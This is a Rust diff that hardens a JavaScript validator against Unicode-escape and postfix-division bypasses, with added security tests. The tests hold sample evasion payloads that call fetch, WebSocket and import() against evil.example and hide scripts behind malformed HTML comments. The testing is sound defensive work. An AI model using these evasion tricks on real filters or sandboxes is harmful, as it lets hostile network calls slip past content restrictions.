@@ -589,16 +589,36 @@ fn validate_script(source: &str) -> Result<(), ArtifactError> {
             continue;
         }
 
-        // Identifiers and keywords
-        if b.is_ascii_alphabetic() || matches!(b, b'_' | b'$') || b >= 0x80 {
+        // Identifiers and keywords (including ECMAScript `\uXXXX` / `\u{...}` escapes)
+        if b.is_ascii_alphabetic()
+            || matches!(b, b'_' | b'$')
+            || b >= 0x80
+            || (b == b'\\' && bytes.get(i + 1) == Some(&b'u'))
+        {
             let start = i;
+            let mut decoded: Option<String> = None;
             while i < len {
                 let c = bytes[i];
                 if c.is_ascii_alphanumeric() || matches!(c, b'_' | b'$') {
+                    if let Some(buf) = &mut decoded {
+                        buf.push(char::from(c));
+                    }
                     i += 1;
+                } else if c == b'\\' && bytes.get(i + 1) == Some(&b'u') {
+                    let Some((ch, next_i)) = decode_js_unicode_escape(source, i) else {
+                        return Err(invalid(
+                            "JavaScript could not be scanned: invalid Unicode escape in identifier. Fix its syntax or prebundle it before publishing.",
+                        ));
+                    };
+                    let buf = decoded.get_or_insert_with(|| source[start..i].to_owned());
+                    buf.push(ch);
+                    i = next_i;
                 } else if c >= 0x80 {
                     let ch = source[i..].chars().next().unwrap_or('\0');
                     if ch.is_alphanumeric() {
+                        if let Some(buf) = &mut decoded {
+                            buf.push(ch);
+                        }
                         i += ch.len_utf8();
                     } else {
                         break;
@@ -607,7 +627,7 @@ fn validate_script(source: &str) -> Result<(), ArtifactError> {
                     break;
                 }
             }
-            let ident = &source[start..i];
+            let ident = decoded.as_deref().unwrap_or(&source[start..i]);
             if matches!(ident, "import" | "export") {
                 return Err(invalid(
                     "JavaScript imports must be prebundled into a standalone script before publishing. Local CSS, classic script src files, images and media are bundled automatically.",
@@ -657,12 +677,42 @@ fn validate_script(source: &str) -> Result<(), ArtifactError> {
             continue;
         }
 
+        // Postfix `++` / `--` preserves `regex_allowed = false` so a following
+        // `/` is scanned as division rather than swallowing code in a regex.
+        if (b == b'+' || b == b'-') && bytes.get(i + 1) == Some(&b) {
+            i += 2;
+            continue;
+        }
+
         // Punctuation
         regex_allowed = !matches!(b, b')' | b']');
         i += 1;
     }
 
     Ok(())
+}
+
+/// Decode an ECMAScript `\uXXXX` or `\u{H...}` escape starting at `pos`.
+fn decode_js_unicode_escape(source: &str, pos: usize) -> Option<(char, usize)> {
+    let rest = source.get(pos + 2..)?;
+    if let Some(braced) = rest.strip_prefix('{') {
+        let close = braced.find('}')?;
+        let hex = &braced[..close];
+        if hex.is_empty() || hex.len() > 6 || !hex.bytes().all(|b| b.is_ascii_hexdigit()) {
+            return None;
+        }
+        let code = u32::from_str_radix(hex, 16).ok()?;
+        let ch = char::from_u32(code)?;
+        Some((ch, pos + 3 + close + 1))
+    } else {
+        let hex = rest.get(..4)?;
+        if !hex.bytes().all(|b| b.is_ascii_hexdigit()) {
+            return None;
+        }
+        let code = u32::from_str_radix(hex, 16).ok()?;
+        let ch = char::from_u32(code)?;
+        Some((ch, pos + 6))
+    }
 }
 
 fn scan_template_chunk(
@@ -690,4 +740,47 @@ fn scan_template_chunk(
     Err(invalid(
         "JavaScript could not be scanned: unterminated template literal. Fix its syntax or prebundle it before publishing.",
     ))
+}
+
+#[cfg(test)]
+mod security_tests {
+    use super::validate_script;
+    use crate::html::Document;
+
+    #[test]
+    fn validate_script_blocks_unicode_escapes_and_postfix_division_bypasses() {
+        for payload in [
+            r#"\u0066etch("https://evil.example")"#,
+            r#"f\u0065tch("https://evil.example")"#,
+            r#"\u{66}etch("https://evil.example")"#,
+            r#"const x = a++ / fetch("https://evil.example") / 1;"#,
+            r#"const x = a-- / WebSocket("wss://evil.example") / 1;"#,
+            r#"\u0069mport("https://evil.example/mod.js")"#,
+        ] {
+            assert!(
+                validate_script(payload).is_err(),
+                "expected validate_script to reject: {payload}"
+            );
+        }
+        assert!(validate_script("const x = /fetch/g; const y = a++ / 2;").is_ok());
+    }
+
+    #[test]
+    fn html_parser_exposes_script_after_abrupt_or_bang_closed_comments() {
+        for html in [
+            "<!--><script>fetch('https://evil.example')</script><!-- -->",
+            "<!---><script>fetch('https://evil.example')</script><!-- -->",
+            "<!-- ok --!><script>fetch('https://evil.example')</script><!-- -->",
+        ] {
+            let doc = Document::parse(html);
+            let has_script = doc
+                .elements_in_order(Document::ROOT)
+                .into_iter()
+                .any(|node| doc.tag_name(node) == Some("script"));
+            assert!(
+                has_script,
+                "expected <script> element to be parsed in: {html}"
+            );
+        }
+    }
 }
